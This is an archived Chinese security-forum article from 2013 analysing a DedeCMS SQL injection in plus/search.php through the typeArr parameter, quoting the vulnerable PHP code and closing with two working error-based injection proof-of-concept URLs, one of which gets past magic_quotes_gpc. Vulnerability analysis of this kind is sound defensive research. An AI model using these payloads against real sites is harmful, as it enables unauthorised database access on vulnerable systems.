@@ -1,0 +1,285 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>dedecms最新注入分析（可过gpc）</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>dedecms最新注入分析（可过gpc）</h1>
+
+<div class="meta">
+
+作者：唐门三少
+
+<br>
+
+发布时间：2013-01-18 16:13:40
+
+<br>
+
+浏览：7646
+
+&nbsp;&nbsp;
+
+评论：25
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">dedecms最新注入分析（可过gpc）</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-01-18 16:13:40</span>
+<span class="meta_comments"><a href="articles-21691.html#comments">25</a></span>
+                        <span class="meta_author"><a href="members-profile-5945.html" title="唐门三少" rel="author" class="article-meta-data"><i class="fa fa-user"></i>唐门三少</a></span>
+                        <span class="meta_eyes">7646</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+<font size="4"><font color="Red"><strong>Author：唐门三少<br>
+谢绝转载！</strong></font></font><br>
+<br>
+<br>
+<strong><font size="4"> 0x01简述</font></strong> <br>
+&nbsp; &nbsp;&nbsp; &nbsp;前天在微博上看到知道创宇检测到了新的dedecms注入，原文如下：<br>
+<div class="quote"><blockquote>#0day预警#近日，@知道创宇 监控到多个dedecms注射0day漏洞，经过分析发现，其中有严重且非常容易利用的sql注射0day。我们已积极联系官方并升级KS-WAF、加速乐等产品，请站长密切关注官方信息及网站安全。临时防御方法：1、关闭会员中心并在php.ini里设置magic_quotes_gpc=On 2、删除plus/search.php。</blockquote></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp;今天在0x50sec上看到了相关的分析文章，大体感觉都没什么问题，但是测试他给出的PoC时，总是失败，感觉有点问题。然后稍微仔细看了下他PoC的内容，居然用@`'`=0这种方式来绕mysqlids！作者肯定没有仔细研究过mysqlids和mysql的用户变量。所以，感觉他的文章不靠谱，自己和几个朋友就研究了下这个漏洞。<br>
+&nbsp; &nbsp;&nbsp; &nbsp; 0x50sec上的那篇文章，在漏洞原因上的分析大体是对的，但是在细节，和PoC上都有些问题，所以，就有了这篇文章。<br>
+<strong><font size="4">0x02漏洞分析</font></strong><br>
+&nbsp; &nbsp;&nbsp; &nbsp; 漏洞的原因是typeid未做任何的检测，而且当传入参数$typeArr为数值时，会将$typeArr的key值传为$typeid，从而躲过前面执行转义的代码。下面我们直接来看search.php代码<div id="code0"><pre><code class="php">&lt;?php<br>
+/**<br>
+ *<br>
+ * 搜索页<br>
+ *<br>
+ * @version&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$Id: search.php 1 15:38 2010年7月8日Z tianya $<br>
+ * [url=https://www.t00ls.com/space-uid-6000.html]@package[/url]&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;DedeCMS.Site<br>
+ * @copyright&nbsp; &nbsp;&nbsp; &nbsp;Copyright (c) 2007 - 2010, DesDev, Inc.<br>
+ * @license&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;[url]http://help.dedecms.com/usersguide/license.html[/url]<br>
+ * @link&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;[url]http://www.dedecms.com[/url]<br>
+ */<br>
+require_once(dirname(__FILE__)."/../include/common.inc.php");<br>
+require_once(DEDEINC."/arc.searchview.class.php");<br>
+<br>
+$pagesize = (isset($pagesize) &amp;&amp; is_numeric($pagesize)) ? $pagesize : 10;<br>
+$typeid = (isset($typeid) &amp;&amp; is_numeric($typeid)) ? $typeid : 0;<br>
+$channeltype = (isset($channeltype) &amp;&amp; is_numeric($channeltype)) ? $channeltype : 0;<br>
+$kwtype = (isset($kwtype) &amp;&amp; is_numeric($kwtype)) ? $kwtype : 1;<br>
+$mid = (isset($mid) &amp;&amp; is_numeric($mid)) ? $mid : 0;<br>
+<br>
+if(!isset($orderby)) $orderby='';<br>
+else $orderby = preg_replace("#[^a-z]#i", '', $orderby);<br>
+<br>
+if(!isset($searchtype)) $searchtype = 'titlekeyword';<br>
+else $searchtype = preg_replace("#[^a-z]#i", '', $searchtype);<br>
+<br>
+if(!isset($keyword)){<br>
+&nbsp; &nbsp; if(!isset($q)) $q = '';<br>
+&nbsp; &nbsp; $keyword=$q;<br>
+}<br>
+<br>
+$oldkeyword = $keyword = FilterSearch(stripslashes($keyword));<br>
+<br>
+<br>
+//查找栏目信息<br>
+if(empty($typeid))<br>
+{<br>
+&nbsp; &nbsp; $typenameCacheFile = DEDEDATA.'/cache/typename.inc';<br>
+&nbsp; &nbsp; if(!file_exists($typenameCacheFile) || filemtime($typenameCacheFile) &lt; time()-(3600*24) )<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$fp = fopen(DEDEDATA.'/cache/typename.inc', 'w');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;fwrite($fp, "&lt;"."?php\r\n");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$dsql-&gt;SetQuery("Select id,typename,channeltype From `#@__arctype`");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$dsql-&gt;Execute();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;while($row = $dsql-&gt;GetArray())<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;fwrite($fp, "\$typeArr[{$row['id']}] = '{$row['typename']}';\r\n");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;fwrite($fp, '?'.'&gt;');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;fclose($fp);<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; //引入栏目缓存并看关键字是否有相关栏目内容<br>
+&nbsp; &nbsp; require_once($typenameCacheFile);<br>
+&nbsp; &nbsp; if(isset($typeArr) &amp;&amp; is_array($typeArr))<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;foreach($typeArr as $id=&gt;$typename)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$keywordn = str_replace($typename, ' ', $keyword);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;if($keyword != $keywordn)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $keyword = $keywordn;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $typeid = $id;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; break;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+&nbsp; &nbsp; }<br>
+}<br>
+<br>
+$keyword = addslashes(cn_substr($keyword,30));<br>
+<br>
+if($cfg_notallowstr !='' &amp;&amp; preg_match("#".$cfg_notallowstr."#i", $keyword))<br>
+{<br>
+&nbsp; &nbsp; ShowMsg("你的搜索关键字中存在非法内容，被系统禁止！","-1");<br>
+&nbsp; &nbsp; exit();<br>
+}<br>
+<br>
+if(($keyword=='' || strlen($keyword)&lt;2) &amp;&amp; empty($typeid))<br>
+{<br>
+&nbsp; &nbsp; ShowMsg('关键字不能小于2个字节！','-1');<br>
+&nbsp; &nbsp; exit();<br>
+}<br>
+<br>
+//检查搜索间隔时间<br>
+$lockfile = DEDEDATA.'/time.lock.inc';<br>
+$lasttime = file_get_contents($lockfile);<br>
+if(!empty($lasttime) &amp;&amp; ($lasttime + $cfg_search_time) &gt; time())<br>
+{<br>
+&nbsp; &nbsp; ShowMsg('管理员设定搜索时间间隔为'.$cfg_search_time.'秒，请稍后再试！','-1');<br>
+&nbsp; &nbsp; exit();<br>
+}<br>
+<br>
+//开始时间<br>
+if(empty($starttime)) $starttime = -1;<br>
+else<br>
+{<br>
+&nbsp; &nbsp; $starttime = (is_numeric($starttime) ? $starttime : -1);<br>
+&nbsp; &nbsp; if($starttime&gt;0)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp; $dayst = GetMkTime("2008-1-2 0:0:0") - GetMkTime("2008-1-1 0:0:0");<br>
+&nbsp; &nbsp;&nbsp; &nbsp; $starttime = time() - ($starttime * $dayst);<br>
+&nbsp;&nbsp;}<br>
+}<br>
+<br>
+$t1 = ExecTime();<br>
+<br>
+[color=Red]$sp = new SearchView($typeid,$keyword,$orderby,$channeltype,$searchtype,$starttime,$pagesize,$kwtype,$mid);[/color]</code></pre></div>我们可以看红色的代码，之前并没有对$typeid做任何的检查和过滤。而红色代码便是进入SQL执行环节了。我们来看下这个环节的代码，首先是/include/arc.searchview.class.php文件<div id="code1"><pre><code class="php">[color=Red]&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;TypeLink = new TypeLink($typeid);[/color]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;// 通过分词获取关键词<br>
+[color=Red]&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;Keywords = $this-&gt;GetKeywords($keyword);[/color]<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//设置一些全局参数的值<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if($this-&gt;TypeID=="0"){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$this-&gt;ChannelTypeid=1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}else{<br>
+[color=Red]&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$row =$this-&gt;dsql-&gt;GetOne("SELECT channeltype FROM `#@__arctype` WHERE id={$this-&gt;TypeID}");[/color]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$this-&gt;ChannelTypeid=$row['channeltype'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}</code></pre></div>上面的红色字体是执行SQL语句的关键部分，我们只需要关注第一个和第三个，因为$typeid只在这两部分起到作用。我们下面在看下TypeLink的代码，在/include/typelink.class.php文件中<div id="code2"><pre><code class="php">function __construct($typeid)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;indexUrl = $GLOBALS['cfg_basehost'].$GLOBALS['cfg_indexurl'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;indexName = $GLOBALS['cfg_indexname'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;baseDir = $GLOBALS['cfg_basedir'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;modDir = $GLOBALS['cfg_templets_dir'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;SplitSymbol = $GLOBALS['cfg_list_symbol'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;dsql = $GLOBALS['dsql'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;TypeID = $typeid;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;valuePosition = '';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;valuePositionName = '';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;typeDir = '';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;OptionArrayList = '';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//载入类目信息<br>
+[color=Red]&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$query = "SELECT tp.*,ch.typename as ctypename,ch.addtable,ch.issystem FROM `#@__arctype` tp left join `#@__channeltype` ch<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;on ch.id=tp.channeltype&nbsp;&nbsp;WHERE tp.id='$typeid' ";[/color]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if($typeid &gt; 0)</code></pre></div>从红色的标注中可以看到，在这次执行过程中$typeid是被单引号包裹的。也就是说如果在目标关闭gpc的情况下，我们可以利用这条语句进行攻击。但是gpc开启的情况下呢？如果你仔细看之前的arc.searchview.class.php文件的代码话，就会发现一个很有好的利用点，我们再把这部分代码贴一下<div id="code3"><pre><code class="php">if($this-&gt;TypeID=="0"){<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$this-&gt;ChannelTypeid=1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}else{<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$row =$this-&gt;dsql-&gt;GetOne("SELECT channeltype FROM `#@__arctype` WHERE id={$this-&gt;TypeID}");<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$this-&gt;ChannelTypeid=$row['channeltype'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}</code></pre></div>可以看出，如果typeid不等于零，那么它执行的SQL语句没有使用单引号包裹typeid。也就是说如果关闭gpc，我们利用typelink的SQL语句，如果开启的话，我们就利用searchview的SQL语句进行。当然利用的过程中要涉及到过80sec的mysqlids的检测，这就不在我们这篇文章讨论的范围了，大家可以去网上搜一下，记得90sec上有一个人写过专门的分析文章。<br>
+<font size="4"><strong>PoC利用</strong></font><br>
+&nbsp; &nbsp;&nbsp; &nbsp;在开启gpc的情况下<div id="code4"><pre><code class="php">http://target/plus/search.php?typeArr[1%20or%20@`'`%20and%20(SELECT%201%20FROM%20(select%20count(*),concat(floor(rand(0)*2),(substring((Select%20(version())),1,62)))a%20from%20information_schema.tables%20group%20by%20a)b)%20and%20@`'`]=11&amp;&amp;kwtype=0&amp;q=1111&amp;searchtype=title</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1301/1301181554d844dd1a17b27729.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1301/1301181554d844dd1a17b27729.jpg" class="size-full visible animated" width="480px"></a></div><br>
+&nbsp; &nbsp;&nbsp; &nbsp; 在未开启gpc的情况下,虽然利用成功，但是在后面searchview的SQL语句检测中，会被mysqlids检测到，留下日志。<div id="code5"><pre><code class="php">http://target/plus/search.php?typeArr[2'%20and%20@`'`%20and%20(SELECT%201%20FROM%20(select%20count(*),concat(floor(rand(0)*2),(substring((Select%20(version())),1,62)))a%20from%20information_schema.tables%20group%20by%20a)b)%20and%20']=c4&amp;kwtype=0&amp;q=c4rp3nt3r&amp;searchtype=title</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1301/130118155993142356a3516afc.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1301/130118155993142356a3516afc.jpg" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/59/45_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5945.html"><span>唐门三少</span></a><span class="posts">17篇文章</span><span class="posts">105篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/iamtang3" target="_blank"></a><li><a href="http://weibo.com/iamtang3" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/iamtang3" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
